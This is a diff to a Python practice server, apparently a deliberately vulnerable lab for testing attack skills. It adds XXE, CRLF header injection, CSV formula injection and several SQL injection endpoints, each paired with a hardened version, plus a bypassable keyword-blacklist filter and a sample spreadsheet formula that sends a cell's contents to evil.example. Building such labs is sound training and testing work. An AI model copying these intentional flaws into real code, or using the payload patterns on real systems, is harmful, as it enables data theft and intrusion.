@@ -50,8 +50,24 @@ ARTEX 攻击技能族自证靶场 —— 故意含漏洞的教学用目标，std
   /cache/page        缓存投毒（漏洞版：缓存键只看路径、忽略 X-Forwarded-Host，非键输入回显进被缓存的响应；
                      /cache/page/secure：响应不可缓存）
   /actuator/env     组件管理端未授权（漏洞版：读到含密钥的环境变量；/secure：403）
+  POST /api/import   XXE（漏洞版展开 DTD 外部实体并读到诱饵配置文件；/api/import/secure 拒绝 DTD/ENTITY）
+  /go?next=          CRLF 注入（漏洞版把 next 原样写进 Location 响应头，可注入额外响应头；
+                     /go/secure 拒绝含 CR/LF 或非相对路径）
+  GET /export/reviews.csv   CSV 公式注入（漏洞版把以 = + - @ 开头的单元格原样导出；
+                     /export/reviews/secure.csv 加单引号前缀使其失效）
+  /api/products?q=   盲注深度（漏洞版：布尔逐位读 secret、UNION 读 orders 表、堆叠写标记；
+                     /api/products/secure 参数化查询，校验加固
+                     /api/products/noerr 关闭报错回显——证明无报错时仍能靠布尔/时间判别）
+  /api/orders?sort=  ORDER BY 注入（漏洞版把 sort 拼进查询，case when 布尔翻转顺序；
+                     /api/orders/secure 白名单校验列名）
+  POST /api/coupon   JSON 内嵌 SQL 注入（漏洞版：body 里的值拼进 SQL，验证两层解析语义；
+                     /api/coupon/secure 参数化）
+  /api/lookup?ip=    带外时间差注入（漏洞版：payload 触发真实 sleep，判定不依赖响应内容；
+                     /api/lookup/secure 参数化）
+  /api/filter?tag=   WAF 风格过滤后的注入（漏洞版：关键字黑名单过滤但可被等价变形绕过；
+                     /api/filter/secure 参数化，绕过不成立）
 """
-import argparse, hashlib, hmac, html, json, base64, os, pickle, re, shutil, sqlite3, tempfile, threading, time, urllib.parse, urllib.request
+import argparse, csv, hashlib, hmac, html, io, json, base64, os, pickle, re, shutil, sqlite3, tempfile, threading, time, urllib.parse, urllib.request
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 
 JWT_SECRET = b"range-secret"
@@ -190,10 +206,103 @@ def db_query(user_input):
     finally:
         con.close()
 
+# ---- XXE / CRLF / CSV 公式注入 辅助 ----
+XXE_ENTITY_RE = re.compile(r'<!ENTITY\s+(\w+)\s+SYSTEM\s+["\']([^"\']+)["\']\s*>', re.I | re.S)
+FORMULA_PREFIXES = ("=", "+", "-", "@", "\t", "\r")
+CSV_FORMULA_CELL = "=HYPERLINK(\"http://evil.example/\"&A1,\"click\")"
+
+def sandbox_file_read(uri):
+    """XXE 靶场的沙箱读取：只允许读本进程自建的根目录与同级诱饵目录；
+    其他真实文件一律返回 None（避免漏洞版被拿来读系统文件）。"""
+    if not uri.lower().startswith("file://"):
+        return None
+    p = urllib.parse.unquote(uri[7:])
+    if re.match(r"^/[A-Za-z]:", p):   # file:///C:/... -> C:/...
+        p = p[1:]
+    real = os.path.realpath(p)
+    allowed = (os.path.realpath(FILES_ROOT) + os.sep, os.path.realpath(FILES_BAIT_DIR) + os.sep)
+    if not any(real.startswith(a) for a in allowed):
+        return None
+    try:
+        with open(real, encoding="utf-8", errors="ignore") as f:
+            return f.read(2000)
+    except Exception:
+        return None
+
+def xxe_expand(body):
+    """极简 DTD 实体展开（漏洞版脆弱解析器语义）：识别 <!ENTITY name SYSTEM "file://...">，
+    把 &name; 替换为文件内容。加固版 /api/import/secure 直接拒绝 DTD，不走到这里。"""
+    ents = {}
+    for name, uri in XXE_ENTITY_RE.findall(body):
+        content = sandbox_file_read(uri)
+        if content is not None:
+            ents[name] = content
+    out = body
+    for name, content in ents.items():
+        out = out.replace("&%s;" % name, content)
+    return out, ents
+
+def csv_export_reviews(secure=False):
+    buf = io.StringIO()
+    w = csv.writer(buf, lineterminator="\r\n")
+    w.writerow(["author", "text"])
+    for r in REVIEWS:
+        row = [r.get("author", ""), r.get("text", "")]
+        if secure:
+            # 加固：公式字符开头的单元格前置单引号，电子表格会按文本处理
+            row = [("'" + c if c[:1] in FORMULA_PREFIXES else c) for c in row]
+        w.writerow(row)
+    return buf.getvalue()
+
 EVAL_RE = re.compile(r"\{\{\s*(\d+)\s*([+*])\s*(\d+)\s*\}\}")
 ECHO_RE = re.compile(r"echo\s+([A-Za-z0-9_\- ]{1,40})")
 SLEEP_RE = re.compile(r"sleep\s+(\d)")
 PHP_RE = re.compile(r"<\?php\s+echo\s+md5\(['\"]([A-Za-z0-9_\-]{1,64})['\"]\);\s*\?>")
+
+# ---- 注入深度扩展：盲注逐位读 / UNION / 堆叠 / ORDER BY / JSON 内嵌 / 带外时间差 / WAF 过滤 ----
+# 靶场用一个共享的 sqlite 文件库承载这些端点，使 UNION 读表、堆叠写标记都能真实发生。
+DEEP_DB = os.path.join(tempfile.gettempdir(), "range-deep-%d.db" % os.getpid())
+DEEP_SECRET = "RANGE-DEEP-SECRET-7421"     # 盲注要逐位读出的目标
+DEEP_STACK_MARK = "RANGE-STACKED-MARK"      # 堆叠注入写入的标记
+DEEP_COUPONS = {}                           # JSON 内嵌注入端点的数据
+WAF_KEYWORDS = ["select", "union", " or ", " and "]   # 只拦关键字，不拦引号与注释符——典型可绕过黑名单
+
+def deep_db():
+    con = sqlite3.connect(DEEP_DB, timeout=5)
+    con.execute("PRAGMA journal_mode=WAL")
+    return con
+
+def deep_db_init():
+    con = deep_db()
+    try:
+        con.execute("DROP TABLE IF EXISTS products")
+        con.execute("DROP TABLE IF EXISTS orders")
+        con.execute("DROP TABLE IF EXISTS audit")
+        con.execute("DROP TABLE IF EXISTS heavy")
+        con.execute("CREATE TABLE products (id INT, name TEXT, price INT)")
+        con.execute("CREATE TABLE orders (id INT, owner TEXT, secret TEXT)")
+        con.execute("CREATE TABLE audit (note TEXT)")
+        # heavy 表只用于「时间差注入」的靶场：注入的笛卡尔积子查询对它做自连接，
+        # 3000 行实测约 0.24s（基线 0.00s），延迟来自 SQL 真正执行。
+        con.execute("CREATE TABLE heavy (x INT)")
+        con.executemany("INSERT INTO products VALUES (?,?,?)",
+                        [(1, "widget", 10), (2, "gadget", 20), (3, "doohickey", 30)])
+        con.executemany("INSERT INTO orders VALUES (?,?,?)",
+                        [(1001, "alice", DEEP_SECRET), (2001, "bob", "B-DEEP-0000")])
+        con.execute("WITH RECURSIVE c(x) AS (SELECT 1 UNION ALL SELECT x+1 FROM c WHERE x < 3000) "
+                    "INSERT INTO heavy SELECT x FROM c")
+        con.commit()
+    finally:
+        con.close()
+
+def waf_filter(s):
+    """模拟「关键字黑名单」WAF：命中的关键字被删掉（不是报错）。
+    这正是可被等价变形绕过的典型写法——只删词、不做参数化。
+    关键语义是**单趟扫描**（一次 re.sub，不回扫删除后的结果）：真实黑名单就是这样工作的，
+    所以 `UNUNIONION` 删掉中间的 `UNION` 后会拼回 `UNION` 而通过——
+    如果回扫（递归删到没有匹配为止），双写绕过就不成立，那是不真实的靶场。"""
+    pat = re.compile("|".join(re.escape(k) for k in sorted(WAF_KEYWORDS, key=len, reverse=True)), re.I)
+    return pat.sub("", s)
 
 UPDIR = "up"
 
@@ -396,6 +505,13 @@ class Handler(BaseHTTPRequestHandler):
             self.cache_get(path)
         elif path.startswith("/actuator/env"):
             self.actuator_get(path)
+        elif path in ("/go", "/go/secure"):
+            self.go_get(path, q)
+        elif path in ("/export/reviews.csv", "/export/reviews/secure.csv"):
+            self.export_get(path)
+        elif path.startswith("/api/products") or path.startswith("/api/orders") \
+                or path.startswith("/api/lookup") or path.startswith("/api/filter"):
+            self.deep_get(path, q)
         elif path.startswith("/shop/"):
             self.shop_get(path, q)
         elif path.startswith("/up/"):
@@ -723,6 +839,176 @@ class Handler(BaseHTTPRequestHandler):
                 self.reply(200, f.read(), "text/plain; charset=utf-8")
         else:
             self.json(404, {"error": "no such endpoint"})
+
+    # ---------- 注入类新增：CRLF 头注入 / CSV 公式导出 / XXE 导入 ----------
+    def go_get(self, path, q):
+        nxt = (q.get("next") or ["/"])[0]
+        if path == "/go/secure":
+            # 加固：只允许站内相对路径；含 CR/LF 或协议相对地址一律 400
+            if any(c in nxt for c in "\r\n") or not nxt.startswith("/") or nxt.startswith("//"):
+                self.json(400, {"error": "invalid redirect target"})
+                return
+            self.reply(302, "redirecting", "text/plain; charset=utf-8",
+                       {"Location": nxt, "Set-Cookie": "visited=1; Path=/"})
+            return
+        # 漏洞：next 解码后原样进 Location 头，CR/LF 会拆出额外响应头（响应拆分 / 头注入）
+        loc = nxt if nxt.startswith("/") else "/" + nxt
+        self.reply(302, "redirecting", "text/plain; charset=utf-8",
+                   {"Location": loc, "Set-Cookie": "visited=1; Path=/"})
+
+    def export_get(self, path):
+        secure = path.endswith("/secure.csv")
+        data = csv_export_reviews(secure)
+        self.reply(200, data, "text/csv; charset=utf-8",
+                   {"Content-Disposition": "attachment; filename=reviews.csv"})
+
+    def import_post(self, path):
+        raw = self.body_str()
+        if path.endswith("/secure"):
+            # 加固：直接拒绝任何 DTD/实体声明（等价于 defusedxml / 关闭 DTD 的解析器）
+            if re.search(r"<!DOCTYPE|<!ENTITY", raw, re.I):
+                self.json(400, {"error": "DTD/ENTITY is not allowed"})
+                return
+            self.json(200, {"imported": True, "items": len(re.findall(r"<item", raw, re.I))})
+            return
+        # 漏洞：按用户提交的 DTD 展开外部实体（沙箱限定的 file:// 读取）
+        out, ents = xxe_expand(raw)
+        self.json(200, {"imported": True, "entities": len(ents), "xml": out[:2000]})
+
+    # ---------- 注入深度：盲注逐位读 / UNION / 堆叠 / ORDER BY / 带外时间差 / WAF 过滤 ----------
+    def deep_get(self, path, q):
+        if path.startswith("/api/products"):
+            self.deep_products(path, q)
+        elif path.startswith("/api/orders"):
+            self.deep_orders(path, q)
+        elif path.startswith("/api/lookup"):
+            self.deep_lookup(path, q)
+        elif path.startswith("/api/filter"):
+            self.deep_filter(path, q)
+        else:
+            self.json(404, {"error": "no such endpoint"})
+
+    def deep_products(self, path, q):
+        """商品搜索。漏洞版把 q 拼进 WHERE；三个变体：
+        /api/products        报错回显 + 布尔可判 + UNION 可用 + 支持堆叠
+        /api/products/noerr  关闭报错回显（只返回 200 + 行数）——证明无报错时仍能判别
+        /api/products/secure 参数化查询"""
+        term = (q.get("q") or [""])[0]
+        con = deep_db()
+        try:
+            if path.endswith("/secure"):
+                cur = con.execute("SELECT id, name, price FROM products WHERE name = ?", (term,))
+                self.json(200, {"rows": cur.fetchall()})
+                return
+            noerr = path.endswith("/noerr")
+            sql = "SELECT id, name, price FROM products WHERE name LIKE '%" + term + "%'"
+            try:
+                if ";" in sql:
+                    # 堆叠注入：分号后第二条语句必须真正执行。python sqlite3 的 execute() 拒绝多语句，
+                    # 这里用 executescript——它正是「把整段用户输入当脚本跑」的语义。
+                    con.executescript(sql)
+                    rows = con.execute("SELECT id, name, price FROM products WHERE name LIKE ?",
+                                       ("%" + term.split(";")[0] + "%",)).fetchall()
+                else:
+                    rows = con.execute(sql).fetchall()
+                con.commit()
+                self.json(200, {"rows": rows})
+            except Exception as e:
+                con.rollback()
+                if noerr:
+                    self.json(200, {"rows": []})   # 关闭报错：统一返回空结果
+                else:
+                    self.reply(500, "query failed: " + str(e), "text/plain; charset=utf-8")
+        finally:
+            con.close()
+
+    def deep_orders(self, path, q):
+        """订单列表。漏洞版把 sort 拼进 ORDER BY（列名位，无法用引号闭合）；
+        case-when 两个分支返回的排序必须不同才能判别——这里用 id 与 secret 两列，
+        id 升序是 alice→bob，secret 升序是 bob→alice，顺序翻转即布尔可判。
+        /api/orders/secure 用白名单校验列名。"""
+        sort = (q.get("sort") or ["id"])[0]
+        con = deep_db()
+        try:
+            if path.endswith("/secure"):
+                allowed = {"id": "id", "owner": "owner", "secret": "secret"}
+                col = allowed.get(sort)
+                if col is None:
+                    self.json(400, {"error": "invalid sort column"}); return
+                cur = con.execute("SELECT id, owner FROM orders ORDER BY " + col)
+                self.json(200, {"rows": cur.fetchall()})
+                return
+            try:
+                cur = con.execute("SELECT id, owner FROM orders ORDER BY " + sort)
+                self.json(200, {"rows": cur.fetchall()})
+            except Exception as e:
+                self.reply(500, "sort failed: " + str(e), "text/plain; charset=utf-8")
+        finally:
+            con.close()
+
+    def deep_lookup(self, path, q):
+        """按 IP 查归属。漏洞版把 ip 拼进查询文本：payload 里的 heavy 笛卡尔积子查询会被 SQLite
+        真实执行，耗时来自 SQL 本身（3000 行自连接约 0.24s），不是探针里写死的 sleep。
+        判定只依赖响应耗时、不看响应内容。
+        /api/lookup/secure 参数化：payload 只作为参数值，永远进不了查询文本，耗时与基线一致。"""
+        ip = (q.get("ip") or [""])[0]
+        con = deep_db()
+        try:
+            if path.endswith("/secure"):
+                cur = con.execute("SELECT ? AS ip, 'local' AS region", (ip,))
+                self.json(200, {"row": cur.fetchone()})
+                return
+            try:
+                cur = con.execute("SELECT '" + ip + "' AS ip, 'local' AS region")
+                self.json(200, {"row": cur.fetchone()})
+            except Exception as e:
+                self.reply(500, "lookup failed: " + str(e), "text/plain; charset=utf-8")
+        finally:
+            con.close()
+
+    def deep_filter(self, path, q):
+        """带关键字黑名单的过滤接口。漏洞版：先过 waf_filter（删关键字）再拼接——
+        只删词不做参数化，可被等价变形（双写、内联注释、大小写）绕过；
+        /api/filter/secure 参数化，绕过不成立。"""
+        tag = (q.get("tag") or [""])[0]
+        con = deep_db()
+        try:
+            if path.endswith("/secure"):
+                cur = con.execute("SELECT id, name FROM products WHERE name = ?", (tag,))
+                self.json(200, {"rows": cur.fetchall()})
+                return
+            filtered = waf_filter(tag)
+            try:
+                cur = con.execute("SELECT id, name FROM products WHERE name LIKE '%" + filtered + "%'")
+                self.json(200, {"rows": cur.fetchall(), "filtered": filtered != tag})
+            except Exception as e:
+                self.reply(500, "filter failed: " + str(e), "text/plain; charset=utf-8")
+        finally:
+            con.close()
+
+    def coupon_post(self, path):
+        """JSON 内嵌注入。漏洞版：body 里的 code 值被拼进 SQL（两层解析：先 JSON 再 SQL）；
+        /api/coupon/secure 参数化。"""
+        try:
+            obj = json.loads(self.body_str() or "{}")
+        except Exception:
+            self.json(400, {"error": "bad json"}); return
+        code = obj.get("code", "")
+        if not isinstance(code, str):
+            self.json(400, {"error": "code must be a string"}); return
+        con = deep_db()
+        try:
+            if path.endswith("/secure"):
+                cur = con.execute("SELECT id, name FROM products WHERE name = ?", (code,))
+                self.json(200, {"coupon": code[:40], "rows": cur.fetchall()})
+                return
+            try:
+                cur = con.execute("SELECT id, name FROM products WHERE name = '" + code + "'")
+                self.json(200, {"coupon": code[:40], "rows": cur.fetchall()})
+            except Exception as e:
+                self.reply(500, "coupon failed: " + str(e), "text/plain; charset=utf-8")
+        finally:
+            con.close()
 
     def do_POST(self):
         pr = urllib.parse.urlparse(self.path)
@@ -1052,6 +1338,10 @@ class Handler(BaseHTTPRequestHandler):
             except Exception:
                 pass
             self.json(200, {"paid": True, "order_id": oid})
+        elif pr.path in ("/api/import", "/api/import/secure"):
+            self.import_post(pr.path)
+        elif pr.path in ("/api/coupon", "/api/coupon/secure"):
+            self.coupon_post(pr.path)
         else:
             self.reply(404, "nope", "text/plain")
 
@@ -1073,6 +1363,10 @@ def main():
         f.write("public readme\n")
     with open(os.path.join(FILES_ROOT, "..", os.path.basename(FILES_BAIT_DIR), "db-config.ini"), "w", encoding="utf-8") as f:
         f.write("[db]\nhost=127.0.0.1\nuser=shop_ro\npassword=RANGE-DB-PASSWORD-SECRET\n")
+    # 注入深度靶场的共享库（products/orders/audit/heavy）
+    if os.path.exists(DEEP_DB):
+        os.remove(DEEP_DB)
+    deep_db_init()
     srv = ThreadingHTTPServer(("127.0.0.1", args.port), Handler)
     print("range on http://127.0.0.1:" + str(args.port), "updir:", UPDIR)
     srv.serve_forever()
